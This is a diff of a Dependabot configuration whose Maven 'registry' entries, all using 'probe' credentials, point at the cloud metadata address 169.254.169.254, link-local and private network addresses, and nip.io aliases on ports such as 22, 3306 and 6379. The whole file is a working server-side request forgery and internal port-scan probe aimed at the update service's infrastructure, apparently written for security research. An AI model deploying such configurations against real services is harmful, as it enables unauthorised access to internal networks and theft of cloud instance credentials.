@@ -1,58 +1,97 @@
 version: 2
 registries:
-  probe-metadata:
+  a-254:
+    type: maven-repository
+    url: http://169.254.169.254/maven
+    username: probe
+    password: probe
+  a-ll1:
+    type: maven-repository
+    url: http://169.254.1.1/maven
+    username: probe
+    password: probe
+  a-ll0:
+    type: maven-repository
+    url: http://169.254.0.1/maven
+    username: probe
+    password: probe
+  a-rfc10:
+    type: maven-repository
+    url: http://10.0.0.1/maven
+    username: probe
+    password: probe
+  a-rfc192:
+    type: maven-repository
+    url: http://192.168.0.1/maven
+    username: probe
+    password: probe
+  a-rfc172:
+    type: maven-repository
+    url: http://172.16.0.1/maven
+    username: probe
+    password: probe
+  b-80:
     type: maven-repository
     url: http://169.254.169.254.nip.io/maven
     username: probe
     password: probe
-  probe-empty:
-    type: maven-repository
-    url: http://169.254.1.1.nip.io/maven
-    username: probe
-    password: probe
-  probe-target:
-    type: maven-repository
-    url: http://ssrf-target.iad.github.net/maven
-    username: probe
-    password: probe
-  probe-bogus:
+  b-80-bogus:
     type: maven-repository
     url: http://169.254.169.254.nip.io/zzz-not-a-real-path-8f3a1
     username: probe
     password: probe
-  probe-canon:
+  b-22:
     type: maven-repository
-    url: http://169.254.169.254.nip.io/computeMetadata/v1
+    url: http://169.254.169.254.nip.io:22/maven
+    username: probe
+    password: probe
+  b-81:
+    type: maven-repository
+    url: http://169.254.169.254.nip.io:81/maven
+    username: probe
+    password: probe
+  b-443:
+    type: maven-repository
+    url: http://169.254.169.254.nip.io:443/maven
+    username: probe
+    password: probe
+  b-8080:
+    type: maven-repository
+    url: http://169.254.169.254.nip.io:8080/maven
+    username: probe
+    password: probe
+  b-3306:
+    type: maven-repository
+    url: http://169.254.169.254.nip.io:3306/maven
+    username: probe
+    password: probe
+  b-6379:
+    type: maven-repository
+    url: http://169.254.169.254.nip.io:6379/maven
     username: probe
     password: probe
 updates:
   - package-ecosystem: maven
-    directory: /
+    directory: /batch-a
     schedule:
       interval: daily
     registries:
-      - probe-metadata
+      - a-254
+      - a-ll1
+      - a-ll0
+      - a-rfc10
+      - a-rfc192
+      - a-rfc172
   - package-ecosystem: maven
-    directory: /probe-empty
+    directory: /batch-b
     schedule:
       interval: daily
     registries:
-      - probe-empty
-  - package-ecosystem: maven
-    directory: /probe-target
-    schedule:
-      interval: daily
-    registries:
-      - probe-target
-  - package-ecosystem: maven
-    directory: /probe-bogus
-    schedule:
-      interval: daily
-    registries:
-      - probe-bogus
-  - package-ecosystem: maven
-    directory: /probe-canon
-    schedule:
-      interval: daily
-    registries:
-      - probe-canon
+      - b-80
+      - b-80-bogus
+      - b-22
+      - b-81
+      - b-443
+      - b-8080
+      - b-3306
+      - b-6379
